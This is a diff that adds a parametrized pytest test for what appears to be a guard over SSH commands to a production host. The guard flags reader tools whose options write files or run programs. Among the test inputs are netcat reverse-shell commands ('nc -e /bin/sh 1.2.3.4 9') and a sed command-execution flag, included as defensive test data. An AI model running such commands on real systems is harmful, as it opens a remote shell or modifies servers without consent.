@@ -365,6 +365,36 @@ def test_what_the_review_of_49c2df42_left_reading_still_passes(command):
     assert _reason(command) is None
 
 
+#: THE LAST PASS: a module or a reader whose option writes a file or runs a program asks — only in that case
+@pytest.mark.parametrize("command, asks", [
+    (f"ssh vps-mainnet 'python3 -m json.tool {ETC}/go.json --outfile /srv/x'", True),
+    (f"ssh vps-mainnet 'python3 -m json.tool --outfile=/srv/x {ETC}/go.json'", True),
+    ("ssh vps-mainnet 'python3 -m json.tool /srv/a /srv/b'", True),
+    (f"ssh vps-mainnet 'python3 -m json.tool {ETC}/go.json'", False),
+    ("ssh vps-mainnet 'sed -n \"w /srv/x\" /srv/a'", True),
+    ("ssh vps-mainnet 'sed \"s/a/b/w /srv/out\" /srv/a'", True),
+    ("ssh vps-mainnet 'sed \"1e touch /srv/x\" /srv/a'", True),
+    ("ssh vps-mainnet 'sed -e \"/x/W /srv/out\" /srv/a'", True),
+    ("ssh vps-mainnet 'sed -f /tmp/s.sed /srv/a'", True),
+    ("ssh vps-mainnet 'sed -n 1p /srv/x; sed s/web/w/ /srv/a; sed -n /error/p /srv/a'", False),
+    ("ssh vps-mainnet 'openssl x509 -in /srv/a.pem -out /srv/b.pem'", True),
+    ("ssh vps-mainnet 'openssl x509 -in /srv/cert.crt -noout -dates'", False),
+    ("ssh vps-mainnet 'xxd -r /tmp/a.hex /srv/x.bin'", True),
+    ("ssh vps-mainnet 'xxd /srv/a /srv/b'", True),
+    ("ssh vps-mainnet 'xxd -l 64 /srv/a'", False),
+    ("ssh vps-mainnet 'tree -o /srv/x /srv'", True),
+    ("ssh vps-mainnet 'tree -L 2 /srv'", False),
+    ("ssh vps-mainnet 'yq -i .a=1 /srv/x.yaml'", True),
+    ("ssh vps-mainnet 'yq .a /srv/x.yaml'", False),
+    ("ssh vps-mainnet 'nc -e /bin/sh 1.2.3.4 9'", True),
+    ("ssh vps-mainnet 'nc -c sh 1.2.3.4 9'", True),
+    ("ssh vps-mainnet 'nc -z localhost 9787'", False),
+    ("ssh vps-mainnet 'top -b -n 1'", False),
+])
+def test_a_reader_s_write_option_asks_only_when_given(command, asks):
+    assert bool(_reason(command)) is asks, command
+
+
 def test_a_heredoc_of_data_that_names_the_machine_and_says_rm_asks_a_false_positive_preferred_to_a_hole():
     """Said as a limit in the docstring: a PR description written by a heredoc that names Mainnet's machine and says
     « rm » in a sentence asks — the guard cannot tell data from a program fed to a shell."""
